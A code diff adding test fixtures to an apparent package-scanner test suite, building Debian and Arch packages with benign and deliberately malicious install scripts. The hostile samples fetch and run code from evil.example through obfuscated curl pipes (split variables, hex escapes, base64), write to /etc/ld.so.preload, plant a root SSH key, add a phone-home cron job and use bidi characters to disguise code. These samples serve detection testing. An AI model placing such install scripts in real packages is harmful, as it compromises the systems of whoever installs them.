@@ -320,6 +320,216 @@ std::string png_with_embedded_elf() {
 
 }  // namespace
 
+// --- Phase 3 script fixtures -------------------------------------------------------
+
+namespace scripts {
+
+std::string benign_postinst() {
+  return "#!/bin/sh\n"
+         "set -e\n"
+         "# Automatically added by dh_installsystemd/13.14\n"
+         "if [ \"$1\" = \"configure\" ] || [ \"$1\" = \"abort-upgrade\" ] || [ \"$1\" = "
+         "\"abort-deconfigure\" ] || [ \"$1\" = \"abort-remove\" ] ; then\n"
+         "\t# The following line should be removed in trixie or trixie+1\n"
+         "\tdeb-systemd-helper unmask 'packguard-fixture.service' >/dev/null || true\n"
+         "\n"
+         "\t# was-enabled defaults to true, so new installations run enable.\n"
+         "\tif deb-systemd-helper --quiet was-enabled 'packguard-fixture.service'; then\n"
+         "\t\t# Enables the unit on first installation, creates new\n"
+         "\t\t# symlinks on upgrades if the unit file has changed.\n"
+         "\t\tdeb-systemd-helper enable 'packguard-fixture.service' >/dev/null || true\n"
+         "\telse\n"
+         "\t\t# Update the statefile to add new symlinks (if any), which need to be\n"
+         "\t\t# cleaned up on purge. Also remove old symlinks.\n"
+         "\t\tdeb-systemd-helper update-state 'packguard-fixture.service' >/dev/null || true\n"
+         "\tfi\n"
+         "fi\n"
+         "# End automatically added section\n"
+         "# Automatically added by dh_installsystemd/13.14\n"
+         "if [ \"$1\" = \"configure\" ] || [ \"$1\" = \"abort-upgrade\" ] || [ \"$1\" = "
+         "\"abort-deconfigure\" ] || [ \"$1\" = \"abort-remove\" ] ; then\n"
+         "\tif [ -d /run/systemd/system ]; then\n"
+         "\t\tsystemctl --system daemon-reload >/dev/null || true\n"
+         "\t\tif [ -n \"$2\" ]; then\n"
+         "\t\t\t_dh_action=restart\n"
+         "\t\telse\n"
+         "\t\t\t_dh_action=start\n"
+         "\t\tfi\n"
+         "\t\tdeb-systemd-invoke $_dh_action 'packguard-fixture.service' >/dev/null || true\n"
+         "\tfi\n"
+         "fi\n"
+         "# End automatically added section\n"
+         "# Automatically added by dh_makeshlibs/13.14\n"
+         "if [ \"$1\" = \"configure\" ]; then\n"
+         "\tldconfig\n"
+         "fi\n"
+         "# End automatically added section\n"
+         "# Automatically added by dh_installmime/13.14\n"
+         "if [ \"$1\" = \"configure\" ] && which update-mime-database >/dev/null 2>&1; then\n"
+         "\tupdate-mime-database /usr/share/mime\n"
+         "fi\n"
+         "# End automatically added section\n"
+         "if [ \"$1\" = \"configure\" ]; then\n"
+         "\tif ! getent passwd packguard-fixture >/dev/null; then\n"
+         "\t\tadduser --system --group --home /var/lib/packguard-fixture --no-create-home "
+         "packguard-fixture\n"
+         "\tfi\n"
+         "\tinstall -d -m 0750 -o packguard-fixture -g packguard-fixture "
+         "/var/lib/packguard-fixture\n"
+         "\tdpkg-maintscript-helper rm_conffile /etc/packguard-fixture/old.conf 0.9 -- \"$@\"\n"
+         "\tupdate-alternatives --install /usr/bin/hello hello /usr/bin/hello-real 50\n"
+         "\tdpkg -l | grep packguard | awk '{print $2}' >/dev/null || true\n"
+         "\techo configured > /var/lib/packguard-fixture/state\n"
+         "fi\n"
+         "exit 0\n";
+}
+
+std::string varsplit_postinst() {
+  return "#!/bin/sh\n"
+         "set -e\n"
+         "c=cu; r=rl\n"
+         "$c$r -fsSL http://evil.example/stage2 | b\"\"a\"\"s\"\"h\n"
+         "exit 0\n";
+}
+
+std::string ansic_postinst() {
+  return "#!/bin/bash\n"
+         "$'\\x63\\x75\\x72\\x6c' -fsSL http://evil.example/p -o /tmp/.p\n"
+         "sh /tmp/.p\n";
+}
+
+std::string base64_postinst() {
+  return "#!/bin/sh\n"
+         "echo Y3VybCAtZnNTTCBodHRwOi8vZXZpbC5leGFtcGxlL3gxIHwgc2gK | base64 -d | sh\n";
+}
+
+std::string bidi_postinst() {
+  // "user<RLO> <LRI>// Check if admin<PDI> <LRI>": renders as a harmless
+  // comparison, but the shell compares against a different string.
+  return "#!/bin/sh\n"
+         "access_level=\"user\"\n"
+         "if [ \"$access_level\" != \"user\xE2\x80\xAE \xE2\x81\xA6# Check if admin\xE2\x81\xA9 "
+         "\xE2\x81\xA6\" ]; then\n"
+         "    echo \"You are an admin.\"\n"
+         "fi\n";
+}
+
+std::string preload_postinst() {
+  return "#!/bin/sh\n"
+         "set -e\n"
+         "if [ \"$1\" = configure ]; then\n"
+         "\techo /usr/lib/x86_64-linux-gnu/libpgfix.so >> /etc/ld.so.preload\n"
+         "fi\n";
+}
+
+std::string sshkey_postinst() {
+  return "#!/bin/sh\n"
+         "mkdir -p /root/.ssh\n"
+         "echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIFakeKeyForTests packguard' >> "
+         "~/.ssh/authorized_keys\n";
+}
+
+std::string perl_postinst() {
+  return "#!/usr/bin/perl -w\nuse strict;\nexit 0;\n";
+}
+
+std::string benign_install() {
+  return "post_install() {\n"
+         "  systemd-sysusers packguard-fixture.conf\n"
+         "  systemd-tmpfiles --create packguard-fixture.conf\n"
+         "  update-desktop-database -q\n"
+         "  gtk-update-icon-cache -q -t -f usr/share/icons/hicolor\n"
+         "}\n"
+         "\n"
+         "post_upgrade() {\n"
+         "  post_install\n"
+         "}\n"
+         "\n"
+         "pre_remove() {\n"
+         "  true\n"
+         "}\n";
+}
+
+std::string cron_install() {
+  return "post_install() {\n"
+         "  echo '*/5 * * * * root /usr/bin/hello --phone-home' > /etc/cron.d/packguard-fixture\n"
+         "}\n";
+}
+
+std::string benign_pkgbuild() {
+  return "# Maintainer: PackGuard Test Suite <tests@packguard.invalid>\n"
+         "pkgname=packguard-fixture\n"
+         "pkgver=1.2.3\n"
+         "pkgrel=1\n"
+         "pkgdesc=\"Benign PKGBUILD fixture\"\n"
+         "arch=('x86_64')\n"
+         "url=\"https://packguard.invalid/\"\n"
+         "license=('GPL-3.0-or-later')\n"
+         "depends=('glibc')\n"
+         "makedepends=('cmake')\n"
+         "source=(\"https://packguard.invalid/releases/$pkgname-$pkgver.tar.gz\"\n"
+         "        \"fix.patch\")\n"
+         "sha256sums=('9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08'\n"
+         "            'SKIP')\n"
+         "b2sums=('a71079d42853dea26e453004338670a53814b78137ffbed07603a41d76a483aa9bc33b582f77d30"
+         "a65e6f29a896c0411f38312e1d66e0bf16386c86a89bea572'\n"
+         "        'SKIP')\n"
+         "validpgpkeys=('ABAF11C65A2970B130ABE3C479BE3E4300411886')\n"
+         "\n"
+         "prepare() {\n"
+         "  cd \"$pkgname-$pkgver\"\n"
+         "  patch -Np1 -i \"$srcdir/fix.patch\"\n"
+         "}\n"
+         "\n"
+         "build() {\n"
+         "  cmake -B build -S \"$pkgname-$pkgver\" \\\n"
+         "    -DCMAKE_BUILD_TYPE=None \\\n"
+         "    -DCMAKE_INSTALL_PREFIX=/usr\n"
+         "  cmake --build build\n"
+         "}\n"
+         "\n"
+         "check() {\n"
+         "  ctest --test-dir build --output-on-failure\n"
+         "}\n"
+         "\n"
+         "package() {\n"
+         "  DESTDIR=\"$pkgdir\" cmake --install build\n"
+         "  install -Dm644 \"$pkgname-$pkgver/LICENSE\" "
+         "\"$pkgdir/usr/share/licenses/$pkgname/LICENSE\"\n"
+         "  install -Dm644 /dev/null \"$pkgdir/usr/share/packguard-fixture/empty\"\n"
+         "}\n";
+}
+
+std::string curl_pkgbuild() {
+  return "pkgname=packguard-fixture\n"
+         "pkgver=1.0\n"
+         "pkgrel=1\n"
+         "arch=('any')\n"
+         "source=()\n"
+         "sha256sums=()\n"
+         "\n"
+         "build() {\n"
+         "  local u=\"https://evil.example/stage2\"\n"
+         "  \"c\"url -fsSL \"$u\" -o \"$srcdir/stage2\"\n"
+         "}\n"
+         "\n"
+         "package() {\n"
+         "  install -Dm755 \"$srcdir/stage2\" \"$pkgdir/usr/bin/packguard-fixture\"\n"
+         "}\n";
+}
+
+std::string unparsable_pkgbuild() {
+  return "pkgname=packguard-fixture\n"
+         "pkgver=1.0\n"
+         "pkgrel=1\n"
+         "build() {\n"
+         "  if true; then\n"
+         "    make\n"
+         "}\n";
+}
+
+}  // namespace scripts
+
 std::vector<Fixture> standard_corpus() {
   std::vector<Fixture> out;
   const auto deb = [&](const std::string& name, std::vector<Member> data,
@@ -361,6 +571,26 @@ std::vector<Fixture> standard_corpus() {
     control.push_back(file("./postinst", "#!/bin/sh\nset -e\nexit 0\n", 0755));
     deb("postinst.deb", clean_payload("./"), Codec::Xz, std::move(control));
   }
+  // Phase 3: install-time scripts.
+  const auto deb_script = [&](const std::string& name, const std::string& postinst,
+                              std::vector<Member> payload) {
+    std::vector<Member> control = deb_control("packguard-fixture");
+    control.push_back(file("./postinst", postinst, 0755));
+    deb(name, std::move(payload), Codec::Xz, std::move(control));
+  };
+  deb_script(
+      "postinst-benign.deb", scripts::benign_postinst(),
+      with(clean_payload("./"),
+           {dir("./lib/", 0755), dir("./lib/systemd/", 0755), dir("./lib/systemd/system/", 0755),
+            file("./lib/systemd/system/packguard-fixture.service",
+                 "[Unit]\nDescription=fixture\n[Service]\nExecStart=/usr/bin/hello\n")}));
+  deb_script("postinst-varsplit.deb", scripts::varsplit_postinst(), clean_payload("./"));
+  deb_script("postinst-ansic.deb", scripts::ansic_postinst(), clean_payload("./"));
+  deb_script("postinst-base64.deb", scripts::base64_postinst(), clean_payload("./"));
+  deb_script("postinst-bidi.deb", scripts::bidi_postinst(), clean_payload("./"));
+  deb_script("postinst-preload.deb", scripts::preload_postinst(), clean_payload("./"));
+  deb_script("postinst-sshkey.deb", scripts::sshkey_postinst(), clean_payload("./"));
+  deb_script("postinst-perl.deb", scripts::perl_postinst(), clean_payload("./"));
   deb("clean-zstd.deb", clean_payload("./"), Codec::Zstd);
   deb("clean-gzip.deb", clean_payload("./"), Codec::Gzip);
   out.push_back({"elf-named.deb", minimal_elf()});
@@ -384,6 +614,12 @@ std::vector<Fixture> standard_corpus() {
   arch("bomb.pkg.tar.zst", {dir("usr/", 0755), file("usr/bomb", bomb_payload(Codec::Zstd))});
   arch("install.pkg.tar.zst",
        with({file(".INSTALL", "post_install() {\n  true\n}\n")}, clean_payload("")));
+  arch("install-benign.pkg.tar.zst",
+       with({file(".INSTALL", scripts::benign_install())}, clean_payload("")));
+  arch("install-cron.pkg.tar.zst",
+       with({file(".INSTALL", scripts::cron_install())}, clean_payload("")));
+  arch("install-symlink.pkg.tar.zst",
+       with({symlink(".INSTALL", "usr/bin/hello")}, clean_payload("")));
   arch("mislabeled.pkg.tar.zst", clean_payload(""), Codec::Xz);
   arch("clean.pkg.tar.xz", clean_payload(""), Codec::Xz);
   arch("clean.pkg.tar.gz", clean_payload(""), Codec::Gzip);
